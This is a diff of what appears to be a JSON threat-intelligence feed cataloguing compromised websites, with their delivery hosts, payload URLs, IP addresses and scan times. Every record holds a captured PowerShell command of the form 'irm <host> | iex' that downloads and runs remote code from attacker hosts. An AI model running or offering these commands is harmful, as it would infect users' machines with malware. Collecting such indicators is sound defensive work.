@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "ironemic.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "172.67.208.115"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxoqhk6h17bd0omlmxkdsflx",
+    "ScannedAt": "2026-12-15T13:25:04.530000+00:00"
+  },
+  {
     "UrlDomain": "alwahadomestic.ae",
     "DeliveryUrl": [
       "browser.older-codes.beer"
@@ -3091,265 +3117,5 @@
     ],
     "ReportId": "cmxnbdyrd0opa0omluu50vwsm",
     "ScannedAt": "2026-12-14T13:34:36.421000+00:00"
-  },
-  {
-    "UrlDomain": "www.polomadeincampania.it",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "89.46.108.66"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxnbcnfd0olz0oml76rngvr2",
-    "ScannedAt": "2026-12-14T13:33:35.065000+00:00"
-  },
-  {
-    "UrlDomain": "www.curtigroup.it",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "89.46.105.83"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxnbcf4e0okt0oml2npmhx39",
-    "ScannedAt": "2026-12-14T13:33:24.269000+00:00"
-  },
-  {
-    "UrlDomain": "rorgame.io",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/c8034f914f90c62d"
-    ],
-    "IP": [
-      "104.21.88.52"
-    ],
-    "Related": [
-      {
-        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29954252",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browser.older-codes.beer/c8034f914f90c62d'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/c8034f914f90c62d"
-    ],
-    "ReportId": "cmxnbbkcv0ohg0omlxh6xwi0n",
-    "ScannedAt": "2026-12-14T13:32:44.438000+00:00"
-  },
-  {
-    "UrlDomain": "horizonteodontologia.com.br",
-    "DeliveryUrl": [
-      "likingdropout.site"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "108.179.192.47"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxnbbhps0ogd0omlqbf5jny9",
-    "ScannedAt": "2026-12-14T13:32:41.015000+00:00"
-  },
-  {
-    "UrlDomain": "centremassiliendelaface.com",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/12d7d32756f229d6"
-    ],
-    "IP": [
-      "54.36.91.62"
-    ],
-    "Related": [],
-    "Payload": "irm 'browser.older-codes.beer/12d7d32756f229d6'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/12d7d32756f229d6"
-    ],
-    "ReportId": "cmxnba3sh0ob60omltlbr4uiw",
-    "ScannedAt": "2026-12-14T13:31:35.027000+00:00"
-  },
-  {
-    "UrlDomain": "gamezland.io",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/a94404dec7bc940d"
-    ],
-    "IP": [
-      "104.21.95.69"
-    ],
-    "Related": [
-      {
-        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29954248",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browser.older-codes.beer/a94404dec7bc940d'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/a94404dec7bc940d"
-    ],
-    "ReportId": "cmxnb7wed0o7x0omldprb33pg",
-    "ScannedAt": "2026-12-14T13:29:53.410000+00:00"
-  },
-  {
-    "UrlDomain": "harmonydogfood.com",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/9f7b128435da6fad"
-    ],
-    "IP": [
-      "69.163.142.66"
-    ],
-    "Related": [],
-    "Payload": "irm 'browser.older-codes.beer/9f7b128435da6fad'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/9f7b128435da6fad"
-    ],
-    "ReportId": "cmxnb2yf00o0y0omlpzvtajcj",
-    "ScannedAt": "2026-12-14T13:26:02.659000+00:00"
-  },
-  {
-    "UrlDomain": "www.viabelli.it",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/c55f8466c626aec8"
-    ],
-    "IP": [
-      "89.46.109.13"
-    ],
-    "Related": [],
-    "Payload": "irm 'browser.older-codes.beer/c55f8466c626aec8'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/c55f8466c626aec8"
-    ],
-    "ReportId": "cmxnb03ja0nx60oml6k8yl7ny",
-    "ScannedAt": "2026-12-14T13:23:49.348000+00:00"
-  },
-  {
-    "UrlDomain": "www.stakles.eu",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/6c49a7ea135ee18b"
-    ],
-    "IP": [
-      "185.5.52.36"
-    ],
-    "Related": [],
-    "Payload": "irm 'browser.older-codes.beer/6c49a7ea135ee18b'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/6c49a7ea135ee18b"
-    ],
-    "ReportId": "cmxnazk6b0nvs0omlk9nfxv6w",
-    "ScannedAt": "2026-12-14T13:23:24.015000+00:00"
-  },
-  {
-    "UrlDomain": "www.cecchettoalmerino.it",
-    "DeliveryUrl": [
-      "likingdropout.site"
-    ],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "89.46.105.68"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxnaw39t0nsw0oml6igr03a8",
-    "ScannedAt": "2026-12-14T13:20:42.374000+00:00"
-  },
-  {
-    "UrlDomain": "neuronsistemas.eti.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "191.6.208.59"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxnavzj30nsr0oml3oulyor5",
-    "ScannedAt": "2026-12-14T13:20:37.392000+00:00"
-  },
-  {
-    "UrlDomain": "www.tagprojetosincentivados.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "IP": [
-      "162.241.2.65"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
-    ],
-    "ReportId": "cmxnatu1y0npi0omll149mjgn",
-    "ScannedAt": "2026-12-14T13:18:57.118000+00:00"
   }
 ]
